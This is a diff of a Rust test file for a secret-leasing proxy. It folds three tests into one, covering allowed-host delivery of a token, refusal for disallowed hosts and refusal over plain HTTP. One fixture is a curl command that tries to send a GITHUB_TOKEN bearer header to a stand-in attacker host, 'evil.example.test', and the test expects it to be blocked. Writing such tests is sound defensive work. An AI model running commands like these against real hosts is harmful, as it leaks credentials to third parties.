@@ -148,96 +148,96 @@ fn port(fixture: &Fixture) -> u16 {
 }
 
 #[tokio::test]
-async fn curl_through_the_proxy_sends_the_real_value_to_an_allowed_host() {
-    let fixture = fixture().await;
-    let lease = fixture
-        .proxy
-        .lease(vec![grant("GITHUB_TOKEN", VALUE, &["*.example.test"])]);
-    let port = port(&fixture);
+async fn the_proxy_sends_a_secret_only_over_https_to_its_hosts() {
+    {
+        let fixture = fixture().await;
+        let lease = fixture
+            .proxy
+            .lease(vec![grant("GITHUB_TOKEN", VALUE, &["*.example.test"])]);
+        let port = port(&fixture);
 
-    let out = run(
-        &lease,
-        &format!(
-            "curl -sS -H \"Authorization: Bearer $GITHUB_TOKEN\" \
-             \"https://api.example.test:{port}/x?token=$GITHUB_TOKEN\" -d \"t=$GITHUB_TOKEN\""
-        ),
-    )
-    .await;
-
-    let seen = fixture.seen.lock().unwrap().clone();
-    assert_eq!(seen.len(), 1, "the server got one request: {out}");
-    assert!(
-        seen[0].contains(&format!("auth=Bearer {VALUE}")),
-        "{}",
-        seen[0]
-    );
-    assert!(seen[0].contains(&format!("token={VALUE}")), "{}", seen[0]);
-    assert!(seen[0].contains(&format!("body=t={VALUE}")), "{}", seen[0]);
-    // The echoed value comes back as the placeholder.
-    assert!(!out.contains(VALUE), "the command saw the value: {out}");
-    assert!(
-        out.contains("auth=Bearer thingy-secret-GITHUB_TOKEN-"),
-        "{out}"
-    );
-}
-
-#[tokio::test]
-async fn a_placeholder_is_refused_for_a_host_its_secret_is_not_allowed_for() {
-    let fixture = fixture().await;
-    let port = port(&fixture);
-    let github = || grant("GITHUB_TOKEN", VALUE, &["api.example.test"]);
-    // Another secret of the same command may go to a host; this one still may not.
-    let other = grant("OTHER_KEY", OTHER_VALUE, &["evil.example.test"]);
-
-    for (grants, name, header, host) in [
-        (
-            vec![github()],
-            "GITHUB_TOKEN",
-            "Authorization: Bearer ",
-            "evil.example.test",
-        ),
-        (
-            vec![github(), other],
-            "OTHER_KEY",
-            "X-Key: ",
-            "api.example.test",
-        ),
-    ] {
-        let lease = fixture.proxy.lease(grants);
         let out = run(
             &lease,
             &format!(
-                "curl -sS -w ' %{{http_code}}' -H \"{header}${name}\" \
-                 https://{host}:{port}/"
+                "curl -sS -H \"Authorization: Bearer $GITHUB_TOKEN\" \
+                 \"https://api.example.test:{port}/x?token=$GITHUB_TOKEN\" -d \"t=$GITHUB_TOKEN\""
             ),
         )
         .await;
 
+        let seen = fixture.seen.lock().unwrap().clone();
+        assert_eq!(seen.len(), 1, "the server got one request: {out}");
         assert!(
-            fixture.seen.lock().unwrap().is_empty(),
-            "{name} reached {host}"
+            seen[0].contains(&format!("auth=Bearer {VALUE}")),
+            "{}",
+            seen[0]
         );
+        assert!(seen[0].contains(&format!("token={VALUE}")), "{}", seen[0]);
+        assert!(seen[0].contains(&format!("body=t={VALUE}")), "{}", seen[0]);
+        // The echoed value comes back as the placeholder.
+        assert!(!out.contains(VALUE), "the command saw the value: {out}");
         assert!(
-            out.contains(&format!("{name} is not allowed for {host}")),
+            out.contains("auth=Bearer thingy-secret-GITHUB_TOKEN-"),
             "{out}"
         );
-        assert!(out.ends_with(" 403"), "{out}");
     }
-}
 
-#[tokio::test]
-async fn a_placeholder_never_goes_over_plain_http() {
-    let fixture = fixture().await;
-    let lease = fixture
-        .proxy
-        .lease(vec![grant("GITHUB_TOKEN", VALUE, &["api.example.test"])]);
-    let port = port(&fixture);
+    {
+        let fixture = fixture().await;
+        let port = port(&fixture);
+        let github = || grant("GITHUB_TOKEN", VALUE, &["api.example.test"]);
+        // Another secret of the same command may go to a host; this one still may not.
+        let other = grant("OTHER_KEY", OTHER_VALUE, &["evil.example.test"]);
 
-    let out = run(
-        &lease,
-        &format!("curl -sS \"http://api.example.test:{port}/?t=$GITHUB_TOKEN\""),
-    )
-    .await;
+        for (grants, name, header, host) in [
+            (
+                vec![github()],
+                "GITHUB_TOKEN",
+                "Authorization: Bearer ",
+                "evil.example.test",
+            ),
+            (
+                vec![github(), other],
+                "OTHER_KEY",
+                "X-Key: ",
+                "api.example.test",
+            ),
+        ] {
+            let lease = fixture.proxy.lease(grants);
+            let out = run(
+                &lease,
+                &format!(
+                    "curl -sS -w ' %{{http_code}}' -H \"{header}${name}\" \
+                     https://{host}:{port}/"
+                ),
+            )
+            .await;
 
-    assert!(out.contains("GITHUB_TOKEN only goes over HTTPS"), "{out}");
+            assert!(
+                fixture.seen.lock().unwrap().is_empty(),
+                "{name} reached {host}"
+            );
+            assert!(
+                out.contains(&format!("{name} is not allowed for {host}")),
+                "{out}"
+            );
+            assert!(out.ends_with(" 403"), "{out}");
+        }
+    }
+
+    {
+        let fixture = fixture().await;
+        let lease = fixture
+            .proxy
+            .lease(vec![grant("GITHUB_TOKEN", VALUE, &["api.example.test"])]);
+        let port = port(&fixture);
+
+        let out = run(
+            &lease,
+            &format!("curl -sS \"http://api.example.test:{port}/?t=$GITHUB_TOKEN\""),
+        )
+        .await;
+
+        assert!(out.contains("GITHUB_TOKEN only goes over HTTPS"), "{out}");
+    }
 }
